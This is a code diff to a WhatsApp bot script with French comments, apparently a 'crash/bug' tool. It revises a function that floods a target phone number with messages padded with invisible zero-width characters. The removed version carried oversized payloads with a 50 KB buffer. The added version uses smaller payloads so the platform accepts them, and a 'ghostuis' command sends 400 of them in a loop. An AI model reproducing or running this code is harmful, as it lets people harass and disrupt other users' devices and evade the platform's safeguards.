@@ -184,40 +184,22 @@ const reply = async (text) => rich.sendMessage(m.chat, {
             }
         });
 
-async function VsxInvisibleHeavy(rich, target, delayMs = 5000) {
-  // Délai avant l'envoi
-  await new Promise(resolve => setTimeout(resolve, delayMs));
+async function VsxInvisibleHeavy(rich, target, delayMs = 800) {
+  // Délai court, pas 5 secondes de merde
+  if (delayMs > 0) await new Promise(r => setTimeout(r, delayMs));
 
-  // Caractères invisibles : zero-width space + zero-width joiner + zero-width non-joiner
-  const invisibleChars = "\u200B\u200C\u200D\uFEFF"; 
-  // On répète à mort pour que ça pèse (300 000 caractères invisibles ≈ ~300 Ko)
-  const heavyInvisible = invisibleChars.repeat(75000); // 4 chars * 75000 = 300 000 chars
+  // Zero-width space + zero-width joiner, répétés modérément (max ~3 Ko)
+  const invisible = "\u200B\u200C\u200D";
+  const payload = invisible.repeat(1000); // ~3 Ko, safe
 
+  // `conversation` simple : WhatsApp accepte, et le texte invisible
+  // reste invisible côté client. Pas de contextInfo lourd qui fait rejeter.
   const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-    extendedTextMessage: {
-      text: heavyInvisible, // invisible à l'écran, mais lourd en données
-      contextInfo: {
-        mentionedJid: ["0@s.whatsapp.net"],
-        forwardingScore: 3,
-        isForwarded: true,
-        businessMessageForwardInfo: {
-          businessOwnerJid: "242068586731@s.whatsapp.net"
-        },
-        externalAdReply: {
-          title: invisibleChars.repeat(25000),   // 100 000 chars invisibles
-          body: invisibleChars.repeat(25000),    // 100 000 chars invisibles
-          thumbnail: Buffer.alloc(50000),        // 50 Ko de buffer random
-          mediaType: 1,
-          renderLargerThumbnail: false,
-          showAdAttribution: true,
-        }
-      }
-    }
+    conversation: payload
   }), { userJid: rich.user.id });
 
   await rich.relayMessage(target, message.message, { messageId: message.key.id });
-}
-
+    }
 // Exemple : envoie après 10 secondes
 // VsxInvisibleHeavy(rich, target, 10000);
 
@@ -1082,29 +1064,29 @@ await VsxBlankNewlaster(rich, target);
 break       
 
 case "ghostuis": {
-   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
-   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+   if (!isCreator) return reply('❌ Only Premium or Owner can use it');
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`);
 
-   let pepec = args[0].replace(/[^0-9]/g, "")
-   let target = pepec + '@s.whatsapp.net'
-   
+   let pepec = args[0].replace(/[^0-9]/g, "");
+   let target = pepec + '@s.whatsapp.net';
+
    reply(`╭─────────────────❍
 │  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
 ╰─────────────────❍
 
-© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`);
 
-await doneress();
+   await doneress();
 
-    for (let i = 0; i < 100; i++) {
-
-await VsxInvisibleHeavy(rich, target);
-await VsxInvisibleHeavy(rich, target);
-await VsxInvisibleHeavy(rich, target);
-await VsxInvisibleHeavy(rich, target);
+   for (let i = 0; i < 100; i++) {
+     // delayMs = 800 ms par appel → 4 × 0.8 s = 3.2 s par itération, ça respire
+     await VsxInvisibleHeavy(rich, target, 800);
+     await VsxInvisibleHeavy(rich, target, 800);
+     await VsxInvisibleHeavy(rich, target, 800);
+     await VsxInvisibleHeavy(rich, target, 800);
+   }
 }
-}
-break  
+break;
 // 🔹  commencement de tout =====================
 
 
